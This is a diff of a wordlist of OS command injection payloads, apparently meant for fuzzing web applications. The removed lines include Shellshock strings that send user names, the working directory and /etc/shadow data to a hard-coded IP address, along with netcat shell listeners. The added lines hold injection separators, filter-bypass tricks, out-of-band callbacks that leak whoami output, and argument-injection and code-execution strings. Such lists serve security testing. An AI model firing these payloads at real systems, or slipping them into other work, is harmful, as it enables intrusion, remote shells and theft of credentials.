@@ -1,100 +1,188 @@
 1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
 /*$(sleep 5)`sleep 5``*/-sleep(5)-'/*$(sleep 5)`sleep 5` #*/-sleep(5)||'"||sleep(5)||"/*`*/
-;ls
-||ls;
-|ls;
-&&ls;
-&ls;
-%0Als
-`ls`
-$(ls)
-&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/passwd&quot;--&gt;
-&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/shadow&quot;--&gt;
-&lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
-/index.html|id|
-;id;
+||sleep 5||"||sleep 5||'||sleep 5||
+&sleep 5&'\"`0&sleep 5&`'
+|ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #' |ping -n 6 127.0.0.1||`ping -c 6 127.0.0.1` #" |ping -n 6 127.0.0.1
 ;id
-;netstat -a;
-;system('cat%20/etc/passwd')
 |id
-|/usr/bin/id
-|id|
-|/usr/bin/id|
-||/usr/bin/id|
-|id;
-||/usr/bin/id;
-;id|
-;|/usr/bin/id|
-\n/bin/ls -al\n
-\n/usr/bin/id\n
-\nid\n
-\n/usr/bin/id;
-\nid;
-\n/usr/bin/id|
-\nid|
-;/usr/bin/id\n
-;id\n
-|usr/bin/id\n
-|nid\n
-`id`
-`/usr/bin/id`
-a);id
+||id
+&id
+&&id
+%0aid
+%0d%0aid
+%26id
+%3Bid
+%7Cid
+';id
+";id
 a;id
-a);id;
-a;id;
-a);id|
-a;id|
-a)|id
 a|id
-a)|id;
-|/bin/ls -al
-a);/usr/bin/id
-a;/usr/bin/id
-a);/usr/bin/id;
-a;/usr/bin/id;
-a);/usr/bin/id|
-a;/usr/bin/id|
-a)|/usr/bin/id
-a|/usr/bin/id
-a)|/usr/bin/id;
+a);id
+a)|id
+';|id
+%0a%0did
+;id;
+|id|
+`id`
+$(id)
+;`id`
+;$(id)
+'$(id)'
+"$(id)"
+a$(id)b
+;/usr/bin/id
+|/usr/bin/id
+;id #
+';id #
+";id #
+;id%00
+|id%00
+;{id,}
+;i''d
+;i""d
+;i\d
+;$@id
+;/???/??n/?d
+;/bin/i?
+;${PATH:0:1}usr${PATH:0:1}bin${PATH:0:1}id
+;cat${IFS}/etc/passwd
+;cat$IFS/etc/passwd
+;cat</etc/passwd
+;{cat,/etc/passwd}
+|cat /etc/hostname
+;uname -a
+$(uname)
+%0aid%0a
+\nid\n
+;sleep 5
+|sleep 5
+||sleep 5
+&sleep 5
+&&sleep 5
+%0asleep 5
+%0d%0asleep 5
+%26sleep 5
+%3Bsleep 5
+%7Csleep 5
+';sleep 5
+";sleep 5
+a;sleep 5
+a|sleep 5
+a);sleep 5
+;sleep${IFS}5
+|sleep${IFS}5
+&&sleep${IFS}5
+%0asleep${IFS}5
+`sleep 5`
+$(sleep 5)
+;`sleep 5`
+;$(sleep 5)
+'$(sleep 5)'
+"`sleep 5`"
+a$(sleep 5)b
+;sleep 5 #
+';sleep 5 #
+";sleep 5 #
+;sleep${IFS}5;#
+;{sleep,5}
+;s''leep 5
+;sl\eep 5
+;/???/sl??p 5
+;ping -c 6 127.0.0.1
+|ping -c 6 127.0.0.1
+&ping -c 6 127.0.0.1&
+& ping -n 6 127.0.0.1 &
+|ping -n 6 127.0.0.1
+&timeout /T 5&
+|timeout /T 5
+& powershell -c Start-Sleep 5 &
+|powershell Start-Sleep -s 5
+;Start-Sleep -s 5
+$(Start-Sleep 5)
+&whoami
+|whoami
+&&whoami
+||whoami
+%26whoami
+& ver
+|ver
+&set
+&echo %USERNAME%
+| type C:\Windows\win.ini
+& type %SYSTEMROOT%\win.ini
+;whoami
+&dir
+`whoami`
+$(whoami)
+"&whoami&"
+'&whoami&'
+^&whoami
+;nslookup {OAST}
+|nslookup {OAST}
+&nslookup {OAST}&
+&&nslookup {OAST}
+||nslookup {OAST}
+%0anslookup {OAST}
+`nslookup {OAST}`
+$(nslookup {OAST})
+;nslookup $(whoami).{OAST}
+`nslookup \`whoami\`.{OAST}`
+;curl http://{OAST}/
+;curl http://{OAST}/$(whoami)
+|curl {OAST}
+$(curl {OAST})
+;wget http://{OAST}/
+|wget -q -O- {OAST}
+;ping -c 1 {OAST}
+&ping -n 1 {OAST}&
+;dig {OAST}
+;host {OAST}
+& nslookup %USERNAME%.{OAST} &
+& powershell -c iwr http://{OAST} &
+&certutil -urlcache -f http://{OAST}/ x&
+';nslookup {OAST};'
+";nslookup {OAST};"
+;nslookup${IFS}{OAST}
+;curl${IFS}{OAST}
+{nslookup,{OAST}}
+-h
+--help
+--version
+-o /dev/null
+--output=/dev/null
+-oProxyCommand=sleep 5
+-oProxyCommand=nslookup {OAST}
+--upload-pack=sleep 5
+--use-compress-program=id
+-exec sleep 5 ;
+--checkpoint=1 --checkpoint-action=exec=sleep 5
 ;system('id')
-;system('/usr/bin/id')
-%0Acat%20/etc/passwd
-%0A/usr/bin/id
-%0Aid
-%0A/usr/bin/id%0A
-%0Aid%0A
-& ping -i 30 127.0.0.1 &
-& ping -n 30 127.0.0.1 &
-%0a ping -i 30 127.0.0.1 %0a
-`ping 127.0.0.1`
-| id
-& id
-; id
-%0a id %0a
-$;/usr/bin/id
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=16?user=\`whoami\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=18?pwd=\`pwd\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=20?shadow=\`grep root /etc/shadow\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=22?uname=\`uname -a\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=24?shell=\`nc -lvvp 1234 -e /bin/bash\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=26?shell=\`nc -lvvp 1236 -e /bin/bash &\`"
-() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=5"
-() { :;}; /bin/bash -c "sleep 1 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=1&?vuln=6"
-() { :;}; /bin/bash -c "sleep 1 && echo vulnerable 1"
-() { :;}; /bin/bash -c "sleep 3 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=3&?vuln=7"
-() { :;}; /bin/bash -c "sleep 3 && echo vulnerable 3"
-() { :;}; /bin/bash -c "sleep 6 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=6&?vuln=8"
-() { :;}; /bin/bash -c "sleep 6 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=9&?vuln=9"
-() { :;}; /bin/bash -c "sleep 6 && echo vulnerable 6"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=17?user=\`whoami\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=19?pwd=\`pwd\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=21?shadow=\`grep root /etc/shadow\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=23?uname=\`uname -a\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=25?shell=\`nc -lvvp 1235 -e /bin/bash\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=27?shell=\`nc -lvvp 1237 -e /bin/bash &\`"
-() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=4"
-cat /etc/hosts
-$(`cat /etc/passwd`)
-cat /etc/passwd
-{{ get_user_file("/etc/passwd") }}
+system('id');
+{${system(id)}}
+${@system("id")}
+__import__('os').popen('id').read()
+';__import__('os').system('sleep 5');'
+require('child_process').execSync('id')
+';require('child_process').execSync('sleep 5');'
+`id`#
+<?php system('id'); ?>
+`
+echo%20AGIYMZ$((69%2B52))$(echo%20AGIYMZ)AGIYMZ
+||
+%20echo%20TDJHRY$((30%2B41))$(echo%20TDJHRY)TDJHRY
+|
+;echo%20MPCSBG$((54%2B42))$(echo%20MPCSBG)MPCSBG
+;
+&echo%20NWMZCF$((57%2B72))$(echo%20NWMZCF)NWMZCF
+'
+|echo%20TJEGSE$((27%2B57))$(echo%20TJEGSE)TJEGSE
+'"
+||echo%20ANSBHE$((26%2B89))$(echo%20ANSBHE)ANSBHE
+"
+&&echo%20PVJXOS$((12%2B1))$(echo%20PVJXOS)PVJXOS
+"'
+%0aecho%20VVIEOJ$((30%2B78))$(echo%20VVIEOJ)VVIEOJ
+&
+%3Becho%20SRPJET$((29%2B34))$(echo%20SRPJET)SRPJET
+&&
+%26echo%20NQPWBV$((16%2B77))$(echo%20NQPWBV)NQPWBV
